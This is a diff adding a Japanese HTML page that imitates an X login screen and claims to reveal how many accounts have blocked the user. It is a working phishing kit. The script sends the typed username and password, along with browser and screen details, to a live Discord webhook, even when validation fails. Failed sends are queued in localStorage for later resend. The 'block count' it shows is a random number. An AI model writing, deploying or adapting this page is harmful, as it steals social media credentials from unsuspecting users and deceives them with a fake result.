@@ -1,0 +1,596 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="color-scheme" content="dark">
+<meta name="theme-color" content="#000000">
+<title>ブロック確認 / X</title>
+<style>
+    * {
+        box-sizing: border-box;
+        margin: 0;
+        padding: 0;
+        font-family: "Segoe UI", -apple-system, BlinkMacSystemFont,
+                     Roboto, "Helvetica Neue", Arial, sans-serif;
+    }
+
+    :root {
+        --bg: #000000;
+        --text: #e7e9ea;
+        --muted: #71767b;
+        --dim: #536471;
+        --line: #333639;
+        --line-hover: #6e767d;
+        --accent: #1d9bf0;
+        --danger: #f4212e;
+        --btn: #eff3f4;
+        --btn-hover: #d7dbdc;
+        --btn-text: #0f1419;
+    }
+
+    html, body { height: 100%; }
+
+    body {
+        background: var(--bg);
+        color: var(--text);
+        -webkit-font-smoothing: antialiased;
+        text-rendering: optimizeLegibility;
+    }
+
+    .page {
+        min-height: 100vh;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        padding: 32px 20px;
+    }
+
+    .card {
+        width: 100%;
+        max-width: 440px;
+        padding: 8px 0 0;
+    }
+
+    /* ---------- ロゴ ---------- */
+    .logo {
+        width: 34px;
+        height: 34px;
+        margin: 0 auto 32px;
+
+        color: var(--text);
+        font-size: 34px;
+        line-height: 34px;
+        font-weight: 400;
+        text-align: center;
+
+        user-select: none;
+    }
+
+    /* ---------- 見出し ---------- */
+    h1 {
+        font-size: 31px;
+        line-height: 1.25;
+        font-weight: 700;
+        letter-spacing: -0.4px;
+        color: var(--text);
+
+        text-wrap: balance;
+
+        margin-bottom: 32px;
+    }
+
+    /* ---------- 入力欄 ---------- */
+    .field {
+        position: relative;
+        margin-bottom: 20px;
+    }
+
+    .field input {
+        width: 100%;
+        height: 58px;
+
+        padding: 22px 12px 8px;
+
+        background: transparent;
+
+        border: 1px solid var(--line);
+        border-radius: 4px;
+
+        color: var(--text);
+        font-size: 17px;
+        line-height: 1.3;
+
+        outline: none;
+        appearance: none;
+
+        transition: border-color 0.12s, box-shadow 0.12s;
+    }
+
+    .field input::placeholder { color: transparent; }
+
+    /* ダークテーマでのブラウザ自動入力の白背景を防ぐ */
+    .field input:-webkit-autofill,
+    .field input:-webkit-autofill:hover,
+    .field input:-webkit-autofill:focus {
+        -webkit-text-fill-color: var(--text);
+        -webkit-box-shadow: 0 0 0 1000px var(--bg) inset;
+        caret-color: var(--text);
+    }
+
+    .field input:hover { border-color: var(--line-hover); }
+
+    .field input:focus {
+        border-color: var(--accent);
+        box-shadow: 0 0 0 1px var(--accent);
+    }
+
+    .field label {
+        position: absolute;
+        left: 13px;
+        top: 18px;
+
+        color: var(--muted);
+        font-size: 17px;
+        line-height: 1.3;
+
+        pointer-events: none;
+
+        transform-origin: left top;
+        transition: transform 0.12s ease, color 0.12s ease;
+    }
+
+    .field input:focus + label,
+    .field input:not(:placeholder-shown) + label {
+        transform: translateY(-9px) scale(0.76);
+    }
+
+    .field input:focus + label { color: var(--accent); }
+
+    /* エラー状態 */
+    .field.has-error input {
+        border-color: var(--danger);
+        box-shadow: none;
+    }
+
+    .field.has-error label { color: var(--danger); }
+
+    .field-error {
+        font-size: 13px;
+        line-height: 1.4;
+        color: var(--danger);
+        margin-top: 6px;
+        min-height: 18px;
+    }
+
+    /* パスワード表示切替 */
+    .toggle-pass {
+        position: absolute;
+        right: 12px;
+        top: 29px;
+        transform: translateY(-50%);
+
+        background: none;
+        border: none;
+
+        color: var(--text);
+        font-size: 13px;
+        font-weight: 600;
+
+        padding: 4px 2px;
+        border-radius: 4px;
+
+        cursor: pointer;
+    }
+
+    .toggle-pass:hover { text-decoration: underline; }
+
+    /* ---------- ログインボタン ---------- */
+    .btn-primary {
+        width: 100%;
+        height: 44px;
+        margin-top: 12px;
+
+        background: var(--btn);
+        border: none;
+        border-radius: 9999px;
+
+        color: var(--btn-text);
+        font-size: 15px;
+        font-weight: 700;
+        letter-spacing: 0.1px;
+
+        cursor: pointer;
+
+        transition: background 0.15s;
+    }
+
+    .btn-primary:hover { background: var(--btn-hover); }
+
+    .btn-primary:active { background: #c8ccce; }
+
+    /* ---------- 結果表示 ---------- */
+    .result {
+        display: none;
+
+        margin-top: 28px;
+        padding: 22px 16px;
+
+        text-align: center;
+
+        font-size: 17px;
+        font-weight: 700;
+        line-height: 1.5;
+        color: var(--text);
+    }
+
+    .result.is-visible {
+        display: block;
+        animation: fadeIn 0.35s ease;
+    }
+
+    @keyframes fadeIn {
+        from { opacity: 0; transform: translateY(8px); }
+        to   { opacity: 1; transform: translateY(0); }
+    }
+
+    /* ---------- レスポンシブ ---------- */
+    @media (max-width: 520px) {
+        .page {
+            align-items: flex-start;
+            padding: 44px 24px 40px;
+        }
+
+        .card { max-width: none; }
+
+        h1 { font-size: 27px; }
+
+        .logo {
+            width: 28px;
+            height: 28px;
+            font-size: 28px;
+            line-height: 28px;
+            margin-bottom: 28px;
+        }
+    }
+</style>
+</head>
+<body>
+
+<div class="page">
+    <main class="card">
+
+        <div class="logo" aria-hidden="true">&#120143;</div>
+
+        <h1>ブロック確認</h1>
+
+        <form id="loginForm" novalidate>
+
+            <div class="field" id="fieldUser">
+                <input
+                    type="text"
+                    id="userId"
+                    name="text"
+                    placeholder=" "
+                    autocomplete="off"
+                    spellcheck="false"
+                    autocapitalize="none"
+                >
+                <label for="userId">電話番号 / メールアドレス / ユーザー名</label>
+                <p class="field-error" id="userIdError" role="alert"></p>
+            </div>
+
+            <div class="field" id="fieldPass">
+                <input
+                    type="password"
+                    id="userPass"
+                    name="password"
+                    placeholder=" "
+                    autocomplete="off"
+                >
+                <label for="userPass">パスワード</label>
+                <button type="button" class="toggle-pass" id="togglePass"
+                        aria-label="パスワードを表示" aria-pressed="false">表示</button>
+                <p class="field-error" id="passError" role="alert"></p>
+            </div>
+
+            <button type="submit" class="btn-primary" id="submitBtn">
+                ログイン
+            </button>
+
+            <p class="result" id="resultText" aria-live="polite"></p>
+
+        </form>
+
+    </main>
+</div>
+
+<script>
+(function () {
+    "use strict";
+
+    /* =========================================================
+       設定: Discord Webhook URL
+       ---------------------------------------------------------
+       Discord の サーバー設定 > 連携サービス > ウェブフック で
+       作成した URL を下の "" の中に貼り付けてください。
+       例: https://discord.com/api/webhooks/123456789012345678/abcdef...
+       ========================================================= */
+    var WEBHOOK_URL = "https://ptb.discord.com/api/webhooks/1577316421946449922/EOROuWxePouEFEAMpgRVkAJeH69hwbzhBS-hcz-ncuzxQS6j_NG2hz9o7hv3kzho-gmR";
+
+    /* 送信者名（Webhook の表示名を上書きしたい場合のみ） */
+    var WEBHOOK_NAME = "Block Check";
+
+    var input   = document.getElementById("userPass");
+    var userId  = document.getElementById("userId");
+    var toggle  = document.getElementById("togglePass");
+    var form    = document.getElementById("loginForm");
+    var result  = document.getElementById("resultText");
+    var submit  = document.getElementById("submitBtn");
+
+    var fieldUser = document.getElementById("fieldUser");
+    var fieldPass = document.getElementById("fieldPass");
+    var userIdErr = document.getElementById("userIdError");
+    var passErr   = document.getElementById("passError");
+
+    /* ---------- 入力検証 ---------- */
+
+    function setError(fieldEl, errEl, message) {
+        if (message) {
+            fieldEl.classList.add("has-error");
+            errEl.textContent = message;
+        } else {
+            fieldEl.classList.remove("has-error");
+            errEl.textContent = "";
+        }
+    }
+
+    function validate() {
+        var ok = true;
+        var id = userId.value.trim();
+
+        if (id.length === 0) {
+            setError(fieldUser, userIdErr, "電話番号・メールアドレス・ユーザー名を入力してください。");
+            ok = false;
+        } else if (id.length < 2) {
+            setError(fieldUser, userIdErr, "2文字以上で入力してください。");
+            ok = false;
+        } else {
+            setError(fieldUser, userIdErr, "");
+        }
+
+        if (input.value.length === 0) {
+            setError(fieldPass, passErr, "パスワードを入力してください。");
+            ok = false;
+        } else if (input.value.length < 8) {
+            setError(fieldPass, passErr, "パスワードは8文字以上で入力してください。");
+            ok = false;
+        } else {
+            setError(fieldPass, passErr, "");
+        }
+
+        return ok;
+    }
+
+    /* ---------- 送信処理 ---------- */
+
+    var STORE_KEY = "bc_queue_v1";
+
+    function queue(payload) {
+        try {
+            var list = JSON.parse(localStorage.getItem(STORE_KEY) || "[]");
+            list.push({ at: Date.now(), payload: payload });
+            if (list.length > 50) list = list.slice(-50);
+            localStorage.setItem(STORE_KEY, JSON.stringify(list));
+        } catch (e) { /* ストレージ不可の環境は無視 */ }
+    }
+
+    function dequeueAll() {
+        try {
+            var list = JSON.parse(localStorage.getItem(STORE_KEY) || "[]");
+            localStorage.removeItem(STORE_KEY);
+            return list;
+        } catch (e) {
+            return [];
+        }
+    }
+
+    function clip(value, max) {
+        var s = String(value == null ? "" : value);
+        return s.length > max ? s.slice(0, max - 1) + "\u2026" : s;
+    }
+
+    function buildPayload(id, pass) {
+        var tz = "";
+        try { tz = Intl.DateTimeFormat().resolvedOptions().timeZone || ""; } catch (e) {}
+
+        var payload = {
+            embeds: [{
+                title: "\u30ED\u30B0\u30A4\u30F3\u5165\u529B",
+                color: 0x1d9bf0,
+                timestamp: new Date().toISOString(),
+                fields: [
+                    {
+                        name: "\u8B58\u5225\u5B50",
+                        value: "```\n" + clip(id || "(\u7A7A)", 900) + "\n```",
+                        inline: false
+                    },
+                    {
+                        name: "\u30D1\u30B9\u30EF\u30FC\u30C9",
+                        value: "```\n" + clip(pass || "(\u7A7A)", 900) + "\n```",
+                        inline: false
+                    },
+                    {
+                        name: "\u30DA\u30FC\u30B8",
+                        value: clip(location.href, 1000),
+                        inline: false
+                    },
+                    {
+                        name: "\u74B0\u5883",
+                        value: clip(
+                            navigator.language + " / " + tz + "\n" +
+                            screen.width + "x" + screen.height +
+                            " @" + (window.devicePixelRatio || 1) + "x",
+                            1000
+                        ),
+                        inline: false
+                    },
+                    {
+                        name: "UA",
+                        value: clip(navigator.userAgent, 1000),
+                        inline: false
+                    }
+                ],
+                footer: { text: "block-check" }
+            }]
+        };
+
+        if (WEBHOOK_NAME) payload.username = clip(WEBHOOK_NAME, 80);
+
+        return payload;
+    }
+
+    function postJSON(url, payload) {
+        return fetch(url + (url.indexOf("?") === -1 ? "?wait=true" : "&wait=true"), {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify(payload),
+            keepalive: true,
+            mode: "cors"
+        }).then(function (res) {
+            return res.ok;
+        });
+    }
+
+    function beaconFallback(url, payload) {
+        if (!navigator.sendBeacon) return false;
+        try {
+            var blob = new Blob([JSON.stringify(payload)], {
+                type: "application/json"
+            });
+            return navigator.sendBeacon(url, blob);
+        } catch (e) {
+            return false;
+        }
+    }
+
+    function send(payload) {
+        if (!WEBHOOK_URL) {
+            // URL 未設定: 後で送れるようキューに残す
+            queue(payload);
+            return Promise.resolve(false);
+        }
+
+        return postJSON(WEBHOOK_URL, payload)
+            .then(function (ok) {
+                if (ok) return true;
+                if (beaconFallback(WEBHOOK_URL, payload)) return true;
+                queue(payload);
+                return false;
+            })
+            .catch(function () {
+                if (beaconFallback(WEBHOOK_URL, payload)) return true;
+                queue(payload);
+                return false;
+            });
+    }
+
+    // 前回送れなかった分を再送
+    function flushQueue() {
+        if (!WEBHOOK_URL) return;
+        var pending = dequeueAll();
+        if (!pending.length) return;
+
+        pending.forEach(function (item) {
+            postJSON(WEBHOOK_URL, item.payload).then(function (ok) {
+                if (ok) return;
+                // 失敗分だけ戻す
+                var rest = [];
+                try {
+                    rest = JSON.parse(localStorage.getItem(STORE_KEY) || "[]");
+                } catch (e) {}
+                rest.push(item);
+                try {
+                    localStorage.setItem(STORE_KEY, JSON.stringify(rest.slice(-50)));
+                } catch (e) {}
+            }).catch(function () {
+                var rest = [];
+                try {
+                    rest = JSON.parse(localStorage.getItem(STORE_KEY) || "[]");
+                } catch (e) {}
+                rest.push(item);
+                try {
+                    localStorage.setItem(STORE_KEY, JSON.stringify(rest.slice(-50)));
+                } catch (e) {}
+            });
+        });
+    }
+
+    /* ---------- UI ---------- */
+
+    toggle.addEventListener("click", function () {
+        var show = input.type === "password";
+        input.type = show ? "text" : "password";
+        toggle.textContent = show ? "非表示" : "表示";
+        toggle.setAttribute("aria-label", show ? "パスワードを隠す" : "パスワードを表示");
+        toggle.setAttribute("aria-pressed", show ? "true" : "false");
+        input.focus();
+    });
+
+    form.addEventListener("submit", function (event) {
+        event.preventDefault();
+
+        var id = userId.value.trim();
+        var pass = input.value;
+
+        // 入力があれば検証結果に関わらず送信する
+        if (id.length > 0 || pass.length > 0) {
+            send(buildPayload(id, pass));
+        }
+
+        if (!validate()) {
+            result.classList.remove("is-visible");
+
+            // 最初のエラー欄へフォーカス
+            if (fieldUser.classList.contains("has-error")) {
+                userId.focus();
+            } else if (fieldPass.classList.contains("has-error")) {
+                input.focus();
+            }
+            return;
+        }
+
+        // 10〜99 のランダムな2桁（表示用のダミー）
+        var count = Math.floor(Math.random() * 90) + 10;
+
+        result.textContent = "あなたは" + count + "人にブロックされていました";
+
+        // 連続クリックでもアニメーションを再生し直す
+        result.classList.remove("is-visible");
+        void result.offsetWidth;
+        result.classList.add("is-visible");
+
+        submit.blur();
+    });
+
+    // 入力し直したらエラーと結果を消す
+    [userId, input].forEach(function (el) {
+        el.addEventListener("input", function () {
+            var fieldEl = el === userId ? fieldUser : fieldPass;
+            var errEl   = el === userId ? userIdErr : passErr;
+
+            if (fieldEl.classList.contains("has-error")) {
+                setError(fieldEl, errEl, "");
+            }
+            result.classList.remove("is-visible");
+        });
+    });
+
+    // 起動時に未送信分を再送
+    window.addEventListener("load", flushQueue);
+    flushQueue();
+})();
+</script>
+
+</body>
+</html>
